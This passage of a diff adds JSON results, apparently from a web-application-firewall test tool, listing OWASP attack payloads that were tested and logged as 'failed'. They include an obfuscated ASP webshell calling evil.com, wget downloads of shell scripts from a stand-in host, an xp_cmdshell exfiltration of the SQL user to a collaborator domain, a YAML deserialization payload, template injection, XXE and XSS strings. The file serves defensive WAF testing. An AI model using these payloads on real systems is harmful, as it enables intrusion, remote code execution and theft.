+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "Ev al (\"Ex\"\u0026\"e\"\u0026\"cute(\"\"Server.ScriptTimeout=3600:On Error Resume Next:Function bd(byVal s):For i=1 To Len(s) Step 2:c=M\"\u0026\"i\"\u0026\"d(s,i,2):If IsNumeric(M\"\u0026\"i\"\u0026\"d(s,i,1)) Then:Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"bd=bd\u0026c\"\u0026\"h\"\u0026\"r(\u0026H\"\"\"\"\u0026c\u0026\"\"\"\")\"\"\"\"):Else:Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"bd=bd\u0026c\"\u0026\"h\"\u0026\"r(\u0026H\"\"\"\"\u0026c\u0026M\"\u0026\"i\"\u0026\"d(s,i 2,2)\u0026\"\"\"\")\"\"\"\"):i=i 2:End If\"\"\u0026c\"\u0026\"h\"\u0026\"r(10)\u0026\"\"Next:End Function:Response.Write(\"\"\"\"@*lxl*@\"\"\"\"):Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"On Error Resume Next:\"\"\"\"\u0026bd(\"\"\"\"44696d20686d3a536574206f626a584d4c3d5365727665722e4372656174654f626a65637428224d53584d4c322e536572766572584d4c4854545022293a6f626a584d4c2e6f70656e2022474554222c22687474703a2f2f6576696c2e636f6d2f6170692e7068703f6b65793d7c786c736c31736b733832646a6173647564736178787878222c66616c73653a6f626a584d4c2e73656e6428293a686d3d6f626a584d4c2e726573706f6e7365546578743a496620686d3c3e224f4b22205468656e3a526573706f6e73652e57726974652822454e4422293a456e642049663a526573706f6e73652e577269746528224c584c2229\"\"\"\")):Response.Write(\"\"\"\"*@lxl@*\"\"\"\"):Response.End\"\")\")",
+                "test_set": "owasp",
+                "test_case": "rce-urlparam",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "Ev al (\"Ex\"\u0026\"e\"\u0026\"cute(\"\"Server.ScriptTimeout=3600:On Error Resume Next:Function bd(byVal s):For i=1 To Len(s) Step 2:c=M\"\u0026\"i\"\u0026\"d(s,i,2):If IsNumeric(M\"\u0026\"i\"\u0026\"d(s,i,1)) Then:Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"bd=bd\u0026c\"\u0026\"h\"\u0026\"r(\u0026H\"\"\"\"\u0026c\u0026\"\"\"\")\"\"\"\"):Else:Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"bd=bd\u0026c\"\u0026\"h\"\u0026\"r(\u0026H\"\"\"\"\u0026c\u0026M\"\u0026\"i\"\u0026\"d(s,i 2,2)\u0026\"\"\"\")\"\"\"\"):i=i 2:End If\"\"\u0026c\"\u0026\"h\"\u0026\"r(10)\u0026\"\"Next:End Function:Response.Write(\"\"\"\"@*lxl*@\"\"\"\"):Ex\"\u0026\"e\"\u0026\"cute(\"\"\"\"On Error Resume Next:\"\"\"\"\u0026bd(\"\"\"\"44696d20686d3a536574206f626a584d4c3d5365727665722e4372656174654f626a65637428224d53584d4c322e536572766572584d4c4854545022293a6f626a584d4c2e6f70656e2022474554222c22687474703a2f2f6576696c2e636f6d2f6170692e7068703f6b65793d7c786c736c31736b733832646a6173647564736178787878222c66616c73653a6f626a584d4c2e73656e6428293a686d3d6f626a584d4c2e726573706f6e7365546578743a496620686d3c3e224f4b22205468656e3a526573706f6e73652e57726974652822454e4422293a456e642049663a526573706f6e73652e577269746528224c584c2229\"\"\"\")):Response.Write(\"\"\"\"*@lxl@*\"\"\"\"):Response.End\"\")\")",
+                "test_set": "owasp",
+                "test_case": "rce-urlparam",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "!!python/object/new:exec [import socket; socket.gethostbyname('somehost.burpcollaborator.net')]",
+                "test_set": "owasp",
+                "test_case": "rce-urlparam",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "!!python/object/new:exec [import socket; socket.gethostbyname('somehost.burpcollaborator.net')]",
+                "test_set": "owasp",
+                "test_case": "rce-urlparam",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ax--exec=`id`--remote=origin",
+                "test_set": "owasp",
+                "test_case": "rce-urlpath",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "; cat /et'c/pa'ss'wd",
+                "test_set": "owasp",
+                "test_case": "rce-urlpath",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ax--exec=`id`--remote=origin",
+                "test_set": "owasp",
+                "test_case": "rce",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "ax--exec=`id`--remote=origin",
+                "test_set": "owasp",
+                "test_case": "rce",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "; cat /et'c/pa'ss'wd",
+                "test_set": "owasp",
+                "test_case": "rce",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "cmd=127.0.0.1 \u0026\u0026 ls /etc",
+                "test_set": "owasp",
+                "test_case": "rce",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";wget http://some_host/sh311.sh",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";wget http://some_host/sh311.sh",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";wget http://some_host/sh311.sh",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";wget http://some_host/sh311.sh",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "|getent+hosts+somehost.burpcollaborator.net.\u0026",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";getent$IFS$9hosts$IFS$9somehost.burpcollaborator.net;echo$IFS$9$((3482*7301));",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";getent$IFS$9hosts$IFS$9somehost.burpcollaborator.net;echo$IFS$9$((3482*7301));",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": ";getent$IFS$9hosts$IFS$9somehost.burpcollaborator.net;echo$IFS$9$((3482*7301));",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "| set /a 3482*7301",
+                "test_set": "owasp",
+                "test_case": "shell-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "(select(0)from(select(sleep(15)))v)/*'+(select(0)from(select(sleep(15)))v)+'%22+(select(0)from(select(sleep(15)))v)+%22*/",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "3;/* a */ DECLARE @c varchar(255);/* b */SELECT @c='ping '+master.sys.fn_varbintohexstr(convert(varbinary,SYSTEM_USER))+'.000.burpcol'+'laborator.net';/*xx*/ EXEC Master.dbo.xp_cmdshell @c;/*xxx*/ EXEC sp_SYS_ProtoOp @id=3",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "-1134')  OR JSON_EXTRACT('{''aKER'': 9648}', '$.aKER') = 9648*7799 AND ('QlYa' LIKE 'QlYa",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "123) AND 12=12  AND JSON_DEPTH('{}') != 2521",
+                "test_set": "owasp",
+                "test_case": "sql-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"wget http://some_host/shell.txt | rename shell.txt shell.php\"--\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"wget http://some_host/shell.txt | rename shell.txt shell.php\"--\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"wget http://some_host/shell.txt | rename shell.txt shell.php\"--\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"ls\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"ls\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"ls\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"dir\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"dir\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!--#exec cmd=\"dir\" --\u003e",
+                "test_set": "owasp",
+                "test_case": "ss-include",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c#assign ex = \"freemarker.template.utility.Execute\"?new()\u003e${ ex(\"id\")}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c#assign ex = \"freemarker.template.utility.Execute\"?new()\u003e${ ex(\"id\")}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c#assign ex = \"freemarker.template.utility.Execute\"?new()\u003e${ ex(\"id\")}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "aaaa\\u0027%2b#{16*8787}%2b\\u0027bbb",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "aaaa\\u0027%2b#{16*8787}%2b\\u0027bbb",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "aaaa\\u0027%2b#{16*8787}%2b\\u0027bbb",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "aaaa\\u0027%2b#{16*8787}%2b\\u0027bbb",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "{{1337*1338}}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "{{1337*1338}}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "{{1337*1338}}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "{{1337*1338}}",
+                "test_set": "owasp",
+                "test_case": "sst-injection",
+                "encoder": "URL",
+                "placeholder": "URL",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!DOCTYPE x SYSTEM \"//x/x\" \u003e \u003cx\u003ea\u003c/x\u003e",
+                "test_set": "owasp",
+                "test_case": "xml-injection",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!DOCTYPE x [ \u003c!ENTITY % y SYSTEM \"//y/y\" \u003e %y; ]\u003e\u003cx\u003ea\u003c/x\u003e",
+                "test_set": "owasp",
+                "test_case": "xml-injection",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!DOCTYPE foo [ \u003c!ELEMENT foo ANY \u003e\u003c!ENTITY xxe SYSTEM \"http://host/text.txt\" \u003e ] \u003e \u003cfoo\u003e\u0026xxe;\u003c/foo\u003e",
+                "test_set": "owasp",
+                "test_case": "xml-injection",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c!DOCTYPE foo [ \u003c!ELEMENT foo ANY \u003e\u003c!ENTITY xxe SYSTEM \"expect://id\"\u003e]\u003e\u003cfoo\u003e\u0026xxe;\u003c/foo\u003e",
+                "test_set": "owasp",
+                "test_case": "xml-injection",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003c?xml version=\"1.0\" encoding=\"UTF-8\"?\u003e\u003c!DOCTYPE x [\u003c!ENTITY % xxe PUBLIC \"any_text\" \"http://evil.com/evil.dtd\"\u003e%xxe;]\u003e\u003croot\u003e\u0026xxe;\u003c/root\u003e",
+                "test_set": "owasp",
+                "test_case": "xml-injection",
+                "encoder": "Plain",
+                "placeholder": "Plain",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cbody onload=alert('test1')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cbody onload=alert('test1')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cbody onload=alert('test1')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cIMG SRC=j\u0026#X41vascript:alert('test')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cIMG SRC=j\u0026#X41vascript:alert('test')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cIMG SRC=j\u0026#X41vascript:alert('test')\u003e",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onwheel=ead(111)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onwheel=ead(111)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"onwheel=ead(111)",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "__proto__[v-if]=_c.constructor('alert(1)')()",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "__proto__[v-if]=_c.constructor('alert(1)')()",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "__proto__[v-if]=_c.constructor('alert(1)')()",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "sometext\u003csvg onload=alert(document.domain)\u003e?mimeType=text/html",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "sometext\u003csvg onload=alert(document.domain)\u003e?mimeType=text/html",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "sometext\u003csvg onload=alert(document.domain)\u003e?mimeType=text/html",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"));if(!self.x)self.x=!alert(document.domain)}catch(e){}//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"));if(!self.x)self.x=!alert(document.domain)}catch(e){}//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\"));if(!self.x)self.x=!alert(document.domain)}catch(e){}//",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
+                "encoder": "Base64Flat",
+                "placeholder": "Base64Flat",
+                "status": 200,
+                "test_result": "failed"
+            },
+            {
+                "payload": "\u003cimg src=x onerror=alert(document.domain)\u003e/all",
+                "test_set": "owasp",
+                "test_case": "xss-scripting",
